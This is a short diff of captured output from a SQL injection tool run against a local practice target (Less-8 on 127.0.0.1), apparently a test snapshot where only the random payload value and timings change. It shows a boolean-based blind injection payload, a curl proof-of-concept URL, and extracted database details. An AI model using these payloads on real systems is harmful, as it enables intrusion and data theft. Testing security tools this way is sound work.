@@ -5,10 +5,10 @@ $ sqlex -u 'http://127.0.0.1:8081/Less-8/?id=1' -t B -b --flush-session --thread
   Backend  : MySQL
   Technique: boolean-based blind
   Title    : AND boolean-based blind - WHERE or HAVING clause
-  Payload  : ' AND 08575=8575-- wXyW
+  Payload  : ' AND 01636=1636-- wXyW
   Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
 
-[POC] curl -sS -k -i 'http://127.0.0.1:8081/Less-8/?id=1%27%20AND%2008575%3D8575--%20wXyW'
+[POC] curl -sS -k -i 'http://127.0.0.1:8081/Less-8/?id=1%27%20AND%2001636%3D1636--%20wXyW'
 
 [INFO] banner: '5.5.44-0ubuntu0.14.04.1'
 [INFO] current database: 'security'
@@ -24,6 +24,6 @@ $ sqlex -u 'http://127.0.0.1:8081/Less-8/?id=1' -t B -b --flush-session --thread
 +----------+----------+
 [INFO] data saved to CSV under session directory
 
-[STATS] 567 requests in 0.7s
+[STATS] 567 requests in 0.6s
 
-[exit=0] [wall=0.7s]
+[exit=0] [wall=0.6s]
